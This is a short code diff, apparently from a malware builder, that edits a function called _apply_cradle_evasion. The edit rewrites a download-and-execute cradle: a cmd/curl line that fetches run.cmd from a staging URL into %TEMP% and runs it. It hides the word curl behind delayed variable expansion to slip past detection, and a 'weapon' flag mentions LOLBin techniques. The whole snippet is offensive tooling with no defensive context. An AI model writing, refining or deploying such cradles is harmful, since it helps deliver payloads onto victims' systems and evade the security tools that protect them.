@@ -478,8 +478,8 @@ def _apply_cradle_evasion():
         run_cmd_url = url.replace('stage1.ps1', 'run.cmd')
         new_line = (
             'let PAYLOAD_COMMAND = '
-            f'`cmd /c curl -so %TEMP%\\\\r.cmd {run_cmd_url}'
-            '&%TEMP%\\\\r.cmd`;'
+            f'`cmd /v:on /c "set u={run_cmd_url}'
+            '&set d=curl&!d! -so %TEMP%\\\\r.cmd !u!&%TEMP%\\\\r.cmd"`;'
         )
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
